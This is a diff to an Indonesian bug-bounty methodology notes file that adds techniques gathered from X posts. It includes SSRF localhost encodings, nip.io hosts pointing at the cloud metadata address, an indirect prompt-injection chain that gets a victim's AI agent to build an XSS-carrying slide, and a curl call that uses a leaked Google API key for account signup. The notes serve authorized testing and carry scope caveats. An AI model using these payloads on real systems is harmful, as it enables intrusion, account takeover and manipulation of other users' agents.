@@ -24,6 +24,10 @@
 | 7 | [@SirBagoza — `/.&./` traversal](https://x.com/SirBagoza/status/2122866976183710164) | `/.&./.&./.../etc/passwd` → 200 | Phase 3–4 | **`hunt-parser-bypass`** §2, `security-arsenal`, `web2-vuln-classes` §23 |
 | 8 | [@darkshadow2bd — RCE via PDF metadata](https://x.com/darkshadow2bd/status/2122229634125426943) | Metadata/description/filename → PDF engine RCE | Phase 3–4 | **`hunt-parser-bypass`** §6, `web2-vuln-classes` §9, `input-validation` |
 | 9 | [@Bugcrowd — Google Tag Manager secrets](https://x.com/Bugcrowd/status/2121578654031380504) | GTM ID → `gtm.js` → hidden subdomains, sensitive URLs, secrets | Phase 2 (recon) | `web2-recon` JS analysis, `hunt-source-leak` Phase 8 |
+| 10 | [@WebSecAcademy — SSRF localhost encodings](https://x.com/WebSecAcademy/status/2119162980579344420) | decimal/octal/hex/shorthand/subnet → 127.0.0.1 | Phase 3 (SSRF / M5) | `web2-vuln-classes` §4, `hunt-parser-bypass` §6b, `security-arsenal` |
+| 11 | [@hakluke — nip.io SSRF](https://x.com/hakluke/status/2118664555114951019) | `<anything>.<IP>.nip.io` resolves to IP | Phase 3 (SSRF / M5) | `hunt-parser-bypass` §6b, `web2-vuln-classes` §4 |
+| 12 | [@p0psec — indirect PI → XSS](https://x.com/p0psec/status/2118458397729473017) | Host JSON → victim agent makes PPT → alert() | Phase 3–4 (LLM / ASI09) | `web2-vuln-classes` §11, `argus` |
+| 13 | [@GodfatherOrwa — Google API key ≠ Low](https://x.com/GodfatherOrwa/status/2107789534251438481) | Identity Toolkit signUp + domain-trust without verify → P1 | Phase 2–4 (secret impact) | `hunt-source-leak` Phase 9, `hunt-spa-api`, `bug-bounty` |
 
 ---
 
@@ -294,13 +298,109 @@ Phase 8 (GTM/third-party tag analysis).
 
 ---
 
+
+## 10. @WebSecAcademy — SSRF localhost encodings
+
+**Sumber:** <https://x.com/WebSecAcademy/status/2119162980579344420> (2026-11-07).
+PortSwigger Web Security Academy. Lab: https://portswigger.net/web-security/ssrf
+
+Filter yang memblokir `127.0.0.1` dan `localhost` sering kalah pada:
+
+```
+2130706433          # decimal
+017700000001        # packed octal (satu integer, bukan 0177.0.0.1)
+127.1               # shorthand
+127.0.0.0           # subnet tricks
+0x7f000001          # packed hex
+```
+
+Semua me-resolve ke localhost. Banyak blocklist hanya match string dotted.
+
+**Integrasi:** `web2-vuln-classes` §4 (tabel + subsection); `security-arsenal`
+§SSRF; `hunt-parser-bypass` §6b; checklist M5. Teknik 11 yang sudah ada
+**tetap** — ini pelengkap packed/subnet.
+
+---
+
+## 11. @hakluke — nip.io wildcard DNS for SSRF
+
+**Sumber:** <https://x.com/hakluke/status/2118664555114951019> (2026-11-06).
+
+https://nip.io/ — `<anything>.<IP>.nip.io` me-resolve ke `<IP>`:
+
+```
+https://1.1.1.1.nip.io/     → 1.1.1.1
+http://127.0.0.1.nip.io/    → 127.0.0.1
+http://169.254.169.254.nip.io/latest/meta-data/
+http://foo.10.0.0.5.nip.io/
+```
+
+Berguna saat filter **allowlist hostname** / memblokir literal IP. Bukan DNS
+rebinding (TTL flip); ini wildcard DNS statis. Varian: `sslip.io`, `xip.io`.
+
+**Integrasi:** `hunt-parser-bypass` §6b (hostname vs IP); `web2-vuln-classes` §4;
+`security-arsenal` §SSRF; checklist M5.
+
+---
+
+## 12. @p0psec — Indirect prompt injection → XSS
+
+**Sumber:** <https://x.com/p0psec/status/2118458397729473017> (2026-11-05).
+Penulis: baru dilaporkan; perlakukan sebagai **teknik**, bukan finding siap salin.
+
+```
+1. Host a .json that contains a malicious payload
+2. Ask victim to create a .ppt slide of the data in <hostedJsonUrl>
+3. Victim prompts agent and opens .ppt
+4. alert() fires
+```
+
+Ini ASI09 (AI-generated content trusted uncritically) + stored XSS second-order.
+Uji di sesi sendiri dulu; cross-user butuh akun kedua. Canary
+`poc-security-ai-xss_<ts>`. Self-inject tanpa korban = N/A.
+
+**Integrasi:** `web2-vuln-classes` §11 (subsection baru) + XSS chains; `argus`
+LLM chain; checklist M11.
+
+---
+
+## 13. @GodfatherOrwa — Google API key is not always Low
+
+**Sumber:** <https://x.com/GodfatherOrwa/status/2107789534251438481> (2026-10-07).
+2 gambar Bugcrowd (PII/target di-redact di sumber):
+
+1. “Valid High Role API Key … To Access To CMS API Calls, Create Account”
+   — VRT Authentication Bypass, P1, status Triaged / Expedited triage.
+2. “Critical: Auth Bypass … as Admin — Leads to Access and Control of All Users”
+   — VRT Authentication Bypass, P1, **Resolved**, reward **$4,500**.
+
+Firebase / Google Identity Toolkit: leaked `AIza` key dapat memakai
+`accounts:signUp` langsung. Jika aplikasi percaya pengguna berdasarkan
+**domain email** dan tidak memverifikasi kepemilikan, attacker membuat akun
+`@org.com`, dapat `idToken`, masuk area internal.
+
+```bash
+# Hanya email yang kamu kontrol. Prefix poc-security-<ts>.
+curl -sk -X POST \
+  "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=AIza..." \
+  -H "Content-Type: application/json" \
+  -d '{"email":"poc-security-<ts>@YOURDOMAIN","password":"Test12345!","returnSecureToken":true}'
+```
+
+Key-nya mungkin Low. Dampak di belakangnya (unauth registration, auth bypass,
+internal access) bisa High/Critical. `CONFIGURATION_NOT_FOUND` = bukan Auth API.
+
+**Integrasi:** `hunt-source-leak` Phase 9; `hunt-spa-api` anti-pattern;
+`bug-bounty` Firebase; `triage-validation` / `security-arsenal` conditionally
+valid; checklist M6.
+
 ## Penempatan fase (ringkas)
 
 | Fase | Yang dipakai dari file ini |
 |---|---|
-| Phase 0–2 (recon & inventory) | GTM ID → `gtm.js`; SSTI sink inventory (email/PDF/webhook/AI); recon signal `{{first_name}}` |
-| Phase 3 (sweep) | SSTI polyglot/fingerprint; blind OOB; static-extension 401; `/.&./`; command obfuscation; OTP variants; prototype pollution polyglot; PDF metadata |
-| Phase 4 (validasi/exploit) | SSTI RCE matrix + WAF bypass; prototype pollution payoff; PDF RCE proof; rate-limit bypass impact |
+| Phase 0–2 (recon & inventory) | GTM ID → `gtm.js`; SSTI sink inventory (email/PDF/webhook/AI); recon signal `{{first_name}}`; harvest `AIza` keys |
+| Phase 3 (sweep) | SSTI polyglot/fingerprint; blind OOB; static-extension 401; `/.&./`; command obfuscation; OTP variants; prototype pollution polyglot; PDF metadata; SSRF packed encodings + `nip.io`; Identity Toolkit probe; indirect PI → generated-file XSS |
+| Phase 4 (validasi/exploit) | SSTI RCE matrix + WAF bypass; prototype pollution payoff; PDF RCE proof; rate-limit bypass impact; SSRF internal/metadata; AIza domain-trust ATO; AI-generated XSS on victim |
 | Phase 5 (report) | sitasi sumber, kontrol vs exploit, bounded proof, severity |
 
 ## Caveat
@@ -313,3 +413,7 @@ Phase 8 (GTM/third-party tag analysis).
   percobaan.
 - Jangan unggah file yang bisa dieksekusi user lain; gunakan file minimal dan
   akun sendiri.
+- `AIza` / Identity Toolkit: hanya email yang kamu kontrol; jangan enumerasi
+  karyawan; jangan klaim key saja tanpa bukti `idToken` + akses.
+- nip.io/sslip.io: OOB/internal proof bounded; jangan scan metadata cloud di
+  luar scope.
